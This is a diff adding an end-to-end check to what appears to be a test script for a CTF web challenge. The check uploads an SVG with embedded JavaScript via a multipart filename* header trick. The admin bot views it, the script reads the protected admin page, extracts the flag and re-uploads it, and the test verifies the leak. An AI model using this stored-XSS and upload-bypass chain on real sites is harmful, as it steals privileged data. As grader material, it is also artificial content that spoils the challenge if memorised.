@@ -1,12 +1,15 @@
 #!/usr/bin/env python3
+import json
 import os
 import time
 import uuid
+from pathlib import Path
 
 import requests
 
 BASE = os.environ.get("TARGET_URL", "http://blackout-ops-target:1337").rstrip("/")
 session = requests.Session()
+EXPECTED_FLAG = json.loads(Path("/opt/test/manifest.json").read_text(encoding="utf-8"))["flag"]
 
 def gql(query, variables=None):
     response = session.post(
@@ -147,4 +150,61 @@ while time.time() < deadline:
 if not svg_passed:
     raise SystemExit("Admin bot did not execute the uploaded SVG evidence")
 
+
 print("BLACKOUT OPS FILENAME-STAR SVG -> ADMIN BOT SMOKE PASS")
+
+flag_svg_name = "flag-evidence-" + uuid.uuid4().hex[:10] + ".svg"
+flag_file_name = "svg-web-flag-" + uuid.uuid4().hex[:10] + ".jpg"
+flag_svg = f"""<svg xmlns="http://www.w3.org/2000/svg"><script><![CDATA[
+fetch('/admin').then(response => response.text()).then(markup => {{
+  const page = new DOMParser().parseFromString(markup, 'text/html');
+  const flag = page.querySelector('h4').textContent.trim();
+  const form = new FormData();
+  form.append('file', new Blob([flag], {{type:'image/jpeg'}}), '{flag_file_name}');
+  return fetch('/upload', {{method:'POST', body:form}});
+}}).then(() => {{
+  setTimeout(() => {{ location.href = '/dashboard'; }}, 250);
+}});
+]]></script></svg>""".encode()
+
+flag_boundary = "----BlackoutSvgFlag" + uuid.uuid4().hex
+flag_multipart = (
+    f"--{flag_boundary}\r\n"
+    f"Content-Disposition: form-data; name=\"file\"; filename=\"evidence.png\"; filename*=UTF-8''{flag_svg_name}\r\n"
+    "Content-Type: image/svg+xml\r\n\r\n"
+).encode() + flag_svg + f"\r\n--{flag_boundary}--\r\n".encode()
+flag_upload = session.post(
+    BASE + "/upload",
+    data=flag_multipart,
+    headers={"Content-Type": f"multipart/form-data; boundary={flag_boundary}"},
+    timeout=15
+)
+assert flag_upload.status_code == 200, (flag_upload.status_code, flag_upload.text)
+
+flag_report = gql(
+    "mutation($title:String!,$details:String!,$url:String){submitIncidentReport(title:$title,details:$details,evidenceUrl:$url){id status}}",
+    {
+        "title": "SVG protected-page review",
+        "details": "Please review this SVG evidence.",
+        "url": "http://127.0.0.1:1337/files/" + flag_svg_name
+    }
+)["submitIncidentReport"]
+assert flag_report["status"] == "PENDING"
+
+deadline = time.time() + 60
+flag_passed = False
+while time.time() < deadline:
+    response = requests.get(BASE + "/files/" + flag_file_name, timeout=10)
+    if response.status_code == 200:
+        retrieved = response.text.strip()
+        assert retrieved == EXPECTED_FLAG, {
+            "expected": EXPECTED_FLAG,
+            "retrieved": retrieved
+        }
+        flag_passed = True
+        break
+    time.sleep(1)
+if not flag_passed:
+    raise SystemExit("Admin bot did not publish the Flag from the filename-star SVG path")
+
+print("BLACKOUT OPS OFFICIAL SVG -> ADMIN BOT -> EXACT WEB FLAG E2E PASS")
